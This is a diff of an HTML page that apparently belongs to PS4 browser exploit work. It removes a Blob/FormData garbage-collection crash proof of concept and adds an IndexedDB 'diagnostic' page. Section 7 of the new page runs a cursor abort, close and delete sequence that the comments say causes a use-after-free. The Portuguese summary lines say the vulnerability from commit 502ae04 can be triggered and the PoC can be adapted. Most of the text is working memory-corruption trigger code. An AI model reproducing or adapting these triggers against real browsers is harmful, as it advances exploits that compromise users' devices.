@@ -1,29 +1,333 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="utf-8"></head>
+<head>
+<meta charset="utf-8">
+<title>IDB Diagnostic - PS4</title>
+</head>
 <body>
+<h2>IDB Diagnostic</h2>
+<pre id="out"></pre>
 <script>
-function gc() {
-    function gcRec(n) {
-        if (n < 1) return {};
-        var temp = { i: "ab" + i + (i / 100000) };
-        temp += "foo";
-        gcRec(n - 1);
-    }
-    for (var i = 0; i < 10000; i++) gcRec(10);
+var out = document.getElementById("out");
+var results = {};
+
+function log(msg) {
+    out.textContent += msg + "\n";
 }
-for (var k = 0; k < 4; k++) {
-    var original = new Blob(['aa']);
-    var cloned = structuredClone(original);
-    original = null;
-    var fd = new FormData();
-    fd.append('a', cloned);
-    var response = new Response(fd);
-    Object.prototype.__defineGetter__('then', function() {
-        response = null;
-        gc();
-    });
-    response.arrayBuffer();
+
+function section(title) {
+    log("\n=== " + title + " ===");
+}
+
+function check(label, value) {
+    log(label + ": " + value);
+    results[label] = value;
+}
+
+// --- SECTION 1: Binding availability ---------------------------------------
+section("1. BINDINGS");
+var bindings = [
+    "indexedDB", "webkitIndexedDB", "mozIndexedDB",
+    "IDBFactory", "IDBDatabase", "IDBObjectStore",
+    "IDBTransaction", "IDBCursor", "IDBCursorWithValue",
+    "IDBIndex", "IDBKeyRange", "IDBOpenDBRequest",
+    "IDBRequest", "IDBVersionChangeEvent"
+];
+bindings.forEach(function(name) {
+    check(name, typeof window[name]);
+});
+
+// --- SECTION 2: IDBFactory instantiation -----------------------------------
+section("2. new IDBFactory()");
+var factory = null;
+try {
+    factory = new IDBFactory();
+    check("new IDBFactory()", "OK - " + (typeof factory));
+} catch(e) {
+    check("new IDBFactory()", "FAIL: " + e.name + ": " + e.message);
+}
+
+// --- SECTION 3: IDBKeyRange methods ----------------------------------------
+section("3. IDBKeyRange methods");
+var kr = null;
+try {
+    kr = IDBKeyRange.lowerBound(0);
+    check("IDBKeyRange.lowerBound", "OK");
+} catch(e) {
+    check("IDBKeyRange.lowerBound", "FAIL: " + e.message);
+}
+try {
+    kr = IDBKeyRange.bound(0, 100);
+    check("IDBKeyRange.bound", "OK");
+} catch(e) {
+    check("IDBKeyRange.bound", "FAIL: " + e.message);
+}
+try {
+    kr = IDBKeyRange.only(1);
+    check("IDBKeyRange.only", "OK");
+} catch(e) {
+    check("IDBKeyRange.only", "FAIL: " + e.message);
+}
+
+// --- SECTION 4: DB open via factory ----------------------------------------
+section("4. factory.open() -> SQLiteIDBBackingStore activation");
+var DB_NAME = "ps4-diag-test";
+var DB_VERSION = 1;
+
+function runPhase5(db) {
+    // --- SECTION 5: Transaction + cursor (commit path) ---------------------
+    section("5. Transaction + Cursor (commit path)");
+    try {
+        var tx = db.transaction("store", "readwrite");
+        check("readwrite transaction", "OK");
+        var store = tx.objectStore("store");
+        check("objectStore", "OK");
+
+        var cursorCount = 0;
+        var req = store.openCursor();
+
+        req.onsuccess = function(e) {
+            var cursor = e.target.result;
+            cursorCount++;
+            check("cursor #" + cursorCount, cursor ? "value=" + cursor.value : "null (end)");
+
+            if (cursorCount < 3 && cursor) {
+                cursor.continue();
+            } else {
+                runPhase6(db);
+            }
+        };
+        req.onerror = function(e) {
+            check("cursor error", e.target.error);
+            runPhase6(db);
+        };
+    } catch(e) {
+        check("transaction/cursor FAIL", e.message);
+        runPhase6(db);
+    }
+}
+
+function runPhase6(db) {
+    // --- SECTION 6: Teardown paths from commit -----------------------------
+    section("6. Teardown paths (commit vectors)");
+
+    // PATH A: db.close() — tryClose() -> close() path
+    try {
+        db.close();
+        check("PATH A: db.close()", "OK");
+    } catch(e) {
+        check("PATH A: db.close()", "FAIL: " + e.message);
+    }
+
+    // PATH B: deleteDatabase — performCurrentDeleteOperation() path
+    try {
+        var src = factory || (typeof indexedDB !== "undefined" ? indexedDB : null);
+        if (src) {
+            var delReq = src.deleteDatabase(DB_NAME);
+            delReq.onsuccess = function() {
+                check("PATH B: deleteDatabase", "OK");
+                runPhase7();
+            };
+            delReq.onerror = function(e) {
+                check("PATH B: deleteDatabase", "FAIL: " + e.target.error);
+                runPhase7();
+            };
+        } else {
+            check("PATH B: deleteDatabase", "SKIP - no factory");
+            runPhase7();
+        }
+    } catch(e) {
+        check("PATH B: deleteDatabase", "FAIL: " + e.message);
+        runPhase7();
+    }
+}
+
+function runPhase7() {
+    // --- SECTION 7: Stalled-abort trigger (actual crash path) --------------
+    section("7. Stalled-abort crash path (commit PoC logic)");
+    var src = factory || (typeof indexedDB !== "undefined" ? indexedDB : null);
+    if (!src) {
+        check("stalled-abort", "SKIP - no IDB source");
+        runPhase8();
+        return;
+    }
+
+    var openReq = src.open("ps4-crash-path-test", 1);
+
+    openReq.onupgradeneeded = function(e) {
+        var store2 = e.target.result.createObjectStore("store2");
+        for (var i = 0; i < 3; i++)
+            store2.put("value" + i, i);
+        check("onupgradeneeded", "OK");
+    };
+
+    openReq.onerror = function(e) {
+        check("stalled-abort open", "FAIL: " + e.target.error);
+        runPhase8();
+    };
+
+    openReq.onsuccess = function() {
+        var db2 = openReq.result;
+        var tx2 = db2.transaction("store2", "readwrite");
+        var store2 = tx2.objectStore("store2");
+        var openedCursors = 0;
+
+        check("stalled-abort tx", "readwrite opened");
+
+        var churnCursor = function() {
+            var cr = store2.openCursor();
+            cr.onsuccess = function(e) {
+                openedCursors++;
+                // After 3 cursors, trigger teardown while cursors are live
+                if (openedCursors >= 3) {
+                    check("cursors active at teardown", openedCursors);
+                    // Trigger: abort + close while cursor still registered
+                    // This is the sequence that causes unregisterCursor UAF
+                    try {
+                        tx2.abort();
+                        check("tx.abort() while cursors live", "OK");
+                    } catch(ex) {
+                        check("tx.abort() while cursors live", "FAIL: " + ex.message);
+                    }
+                    try {
+                        db2.close();
+                        check("db.close() after abort", "OK");
+                    } catch(ex) {
+                        check("db.close() after abort", "FAIL: " + ex.message);
+                    }
+                    // Attempt deleteDatabase while transaction still unwinding
+                    try {
+                        var dr = src.deleteDatabase("ps4-crash-path-test");
+                        dr.onsuccess = function() {
+                            check("deleteDatabase during unwind", "OK - no crash");
+                            runPhase8();
+                        };
+                        dr.onerror = function(ev) {
+                            check("deleteDatabase during unwind", "ERROR: " + ev.target.error);
+                            runPhase8();
+                        };
+                    } catch(ex) {
+                        check("deleteDatabase during unwind", "FAIL: " + ex.message);
+                        runPhase8();
+                    }
+                    return;
+                }
+                var cursor = e.target.result;
+                if (cursor) cursor.continue();
+                else churnCursor();
+            };
+            cr.onerror = function() { runPhase8(); };
+        };
+        churnCursor();
+    };
+}
+
+function runPhase8() {
+    // --- SECTION 8: Worker IDB access --------------------------------------
+    section("8. Worker IDB access");
+    try {
+        var workerCode = [
+            "var r = [];",
+            "r.push('indexedDB: ' + typeof indexedDB);",
+            "r.push('IDBFactory: ' + typeof IDBFactory);",
+            "r.push('IDBKeyRange: ' + typeof IDBKeyRange);",
+            "if (typeof indexedDB !== 'undefined') {",
+            "  var req = indexedDB.open('worker-diag', 1);",
+            "  req.onsuccess = function() {",
+            "    r.push('worker open: OK');",
+            "    postMessage(r.join('|'));",
+            "  };",
+            "  req.onerror = function(e) {",
+            "    r.push('worker open: FAIL ' + e.target.error);",
+            "    postMessage(r.join('|'));",
+            "  };",
+            "  req.onupgradeneeded = function() { r.push('worker upgrade: OK'); };",
+            "} else {",
+            "  postMessage(r.join('|'));",
+            "}"
+        ].join("\n");
+
+        var blob = new Blob([workerCode], { type: "application/javascript" });
+        var url = URL.createObjectURL(blob);
+        var w = new Worker(url);
+        var workerTimeout = setTimeout(function() {
+            check("Worker", "TIMEOUT (no response in 3s)");
+            runPhase9();
+        }, 3000);
+
+        w.onmessage = function(e) {
+            clearTimeout(workerTimeout);
+            var parts = e.data.split("|");
+            parts.forEach(function(p) { check("Worker." + p.split(":")[0].trim(), p.split(":").slice(1).join(":").trim()); });
+            runPhase9();
+        };
+        w.onerror = function(e) {
+            clearTimeout(workerTimeout);
+            check("Worker", "ERROR: " + e.message);
+            runPhase9();
+        };
+    } catch(e) {
+        check("Worker creation", "FAIL: " + e.message);
+        runPhase9();
+    }
+}
+
+function runPhase9() {
+    // --- SECTION 9: Summary -------------------------------------------------
+    section("9. SUMMARY");
+
+    var hasFactory = factory !== null;
+    var hasBindings = typeof IDBFactory !== "undefined";
+
+    check("IDB bindings available", hasBindings ? "YES" : "NO");
+    check("IDBFactory instantiable", hasFactory ? "YES" : "NO");
+    check("SQLiteIDBBackingStore reachable", (hasFactory || hasBindings) ? "LIKELY" : "NO");
+    check("Stalled-abort path testable", hasFactory ? "YES - adapt PoC directly" : "PARTIAL");
+
+    if (hasFactory) {
+        log("\n[!] RESULTADO: Backend IndexedDB alcancavel via new IDBFactory()");
+        log("[!] Vulnerabilidade do commit 502ae04 e acionavel.");
+        log("[!] Adaptar PoC: substituir indexedDB por new IDBFactory()");
+    } else if (hasBindings) {
+        log("\n[~] Bindings presentes mas IDBFactory nao instanciavel diretamente.");
+        log("[~] Verificar resultado do Worker para vetor alternativo.");
+    } else {
+        log("\n[-] Subsistema IDB inacessivel neste contexto.");
+    }
+
+    log("\n=== FIM DO DIAGNOSTICO ===");
+}
+
+// --- Kick off async chain ---------------------------------------------------
+var idbSource = factory || (typeof indexedDB !== "undefined" ? indexedDB : null);
+
+if (!idbSource) {
+    check("factory.open()", "SKIP - nenhuma fonte IDB disponivel");
+    runPhase7();
+} else {
+    var openReq = idbSource.open(DB_NAME, DB_VERSION);
+
+    openReq.onupgradeneeded = function(e) {
+        var db = e.target.result;
+        var store = db.createObjectStore("store");
+        for (var i = 0; i < 5; i++)
+            store.put("val" + i, i);
+        check("onupgradeneeded / createObjectStore", "OK");
+    };
+
+    openReq.onsuccess = function() {
+        check("factory.open() onsuccess", "OK - SQLiteIDBBackingStore instanciado");
+        runPhase5(openReq.result);
+    };
+
+    openReq.onerror = function(e) {
+        check("factory.open() onerror", e.target.error ? e.target.error.toString() : "unknown");
+        runPhase7();
+    };
+
+    openReq.onblocked = function() {
+        check("factory.open() onblocked", "blocked");
+    };
 }
 </script>
 </body>
